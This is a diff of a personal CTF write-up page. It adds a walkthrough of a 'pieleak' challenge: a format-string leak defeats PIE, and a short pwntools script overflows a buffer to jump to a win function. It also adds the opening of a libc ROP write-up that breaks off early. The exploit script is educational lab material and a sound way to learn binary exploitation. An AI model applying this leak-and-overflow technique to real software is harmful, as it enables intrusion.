@@ -500,6 +500,7 @@ algorithm to only require a minimum of two images of an image vault to rebuild p
 				<ul class="overflow-fix">
 					<li><a class="tab-active pic-coll-tabs" data-id="Pwntools1">Pwntools1!</a></li>
 					<li><a class="pic-coll-tabs" data-id="More">Pieleak1!</a></li>
+					<li><a class="pic-coll-tabs" data-id="more2">LibcRop1!</a></li>
 				</ul>
 			</nav>
 			<div id="Pwntools1" class="pic-coll">
@@ -560,6 +561,73 @@ p.interactive()
 					<h3 class="pr-desc" style="font-weight: bold;">Getting Started</h3><br>
 					<p class="pr-desc">Adding PIE essentailly means addresses are randomised, this gives us a challenge when doing our well...challenge, obviously chmod +x "file" to format it</p> <br>
 					<p class="pr-desc">Since addresses are randomised we can employ pwndbg to find out where our leak will be located, which should be at main. Using pwndbg pieleak in our terminal, then run, then vmmap to find our main gives us the following: </p><br>
+					<a><img src="https://ashgreytray.github.io./ctf-assets/1-pieleak1.png" style="display:block;"></img></a><br>
+					<h3 class="pr-desc" style="font-weight: bold;">So What Do I Do Now?</h3><br>
+					<p class="pr-desc">Okay, let's break this down step by step, now that we know what our leak should look like, using %n$p to find our leak gives us %21$p which looks promising:</p><br>
+					<a><img src="https://ashgreytray.github.io./ctf-assets/2-pieleak1.png" style="display:block;"></img></a>
+					<p class="pr-desc">Testing this leak in pwndbg gives us 0x5555555544cf, which means its inside our main, looking at binary ninja, we can locate the main and win binaries at 0x4cf and 0x4b9, which is 16 apart in hex.</p><br>
+					<a><img src="https://ashgreytray.github.io./ctf-assets/3-pieleak1.png" style="display:block;"></img></a>
+					<p class="pr-desc">With all this information we can write our script to complete the CTF</p><br>
+					<h3 class="pr-desc" style="font-weight: bold;">Our Solution</h3><br>
+					<p class="pr-desc">It's best to utilise pwntools here, first you have to run the following</p><br>
+					<pre><code class="inline-code">
+python3 -m venv venv
+source ./venv/bin/activate
+pip install pwntools
+</code></pre><br>
+					<p class="pr-desc">After this we can start to use pwntools, doing <code class="inline-code">nano pieleak1.py</code> will let you start writing to a python file</p><br>
+										<pre><code class="inline-code">
+from pwn import *
+
+p = process("./pieleak")
+gdb.attach(p)
+p.sendline("%21$p")
+leak = p.recvline()
+parsed = int(leak, 16)
+
+offset = 0x4cf
+base = parsed - offset
+win = 0x4b9
+win_addr = base + win
+print(hex(win_addr))
+
+p.sendline(b"A"*72+p64(win_addr))
+p.interactive()
+</code></pre><br>
+					<p class="pr-desc">Breaking it down line by line here, this code:</p><br>
+					<p class="pr-desc">1. Imports pwntools</p><br>
+					<p class="pr-desc">2. Runs ./pieleak in your terminal to start the challenge</p><br>
+					<p class="pr-desc">3. Attaches gbd, which is actually our pwndbg.</p><br>
+					<p class="pr-desc">4. We send our leak "%21$p", then associate that to a variable, getting the base 16.</p><br>
+					<p class="pr-desc">5. We calculate the offset, using the main and parsed value, and find the win address using the value from binary ninja and base.</p><br>
+					<p class="pr-desc">6. Calculates the end win address and overflows 72 bytes to access the binary. This then uses p64 to send the end win address as raw bytes.</p><br>
+					<p class="pr-desc">Since you've written the code <code class="inline-code">python pieleak1.py</code> should show that you have properly completed this CTF :)</p> 
+					<a><img src="https://ashgreytray.github.io./ctf-assets/4-pieleak1.png" style="display:block;"></img></a>
+					
+					
+					<div class="tag-list">
+						<p class="tag">PWNTOOLS</p>
+						<p class="tag">UNIX</p>
+						<p class="tag">BINARY NINJA</p>
+						<p class="tag">PIE</p>
+					</div>
+					<br>
+					<p><a href="https://ashgreytray.github.io./ctf-assets/pieleak" download>[CTF File]</a></p> <p><a href="https://ashgreytray.github.io./ctf-assets/pieleak.c" download>[Source Code]</a></p>
+				</li>
+			</ul>
+			</div>
+		</div>
+					<div id="more2" class="pic-coll">
+			<ul id="pr-list">
+				<li>
+					<p class="pr-title">Hopefully this is an actual CTF Writeup</p>
+					<h3 class="pr-desc" style="font-weight: bold;">Getting Started</h3><br>
+					<p><a href="https://ashgreytray.github.io./ctf-assets/libc_rop.zip" download>[CTF Files]</a></p>
+					<p class="pr-desc">Hi, return oriented programming, otherwise known as ROP is really important when it comes to pwn. ROP gadgets are even more important. While they may be sitting around somewhere, sometimes you may not have any in a given file.</p> <br>
+					<p class="pr-desc">Luckily for us, libc exists. It's a massive library with code for pretty much anything. And you can access it somewhat easily, as just about every C file has a component of libc in it.</p><br>
+					<p class="pr-desc">Now, taking a look at the code, we are given a main function that lets us see the address of a printf function, and that's it. There are no obvious ROP gadgets for us to use. Nor a bin/sh function.</p><br>
+					<p class="pr-desc">Utilising the magic of <a href='https://github.com/jonathansalwan/ropgadget'>ROPgadget</a> we can check the binary of the executible and look for a ret. That gives us a lot of addresses, but we want to find a pop, ret.</p><br>
+					
 					<a><img src="https://ashgreytray.github.io./ctf-assets/1-pieleak1.png" style="display:block;"></img></a><br>
 					<h3 class="pr-desc" style="font-weight: bold;">So What Do I Do Now?</h3><br>
 					<p class="pr-desc">Okay, let's break this down step by step, now that we know what our leak should look like, using %n$p to find our leak gives us %21$p which looks promising:</p><br>
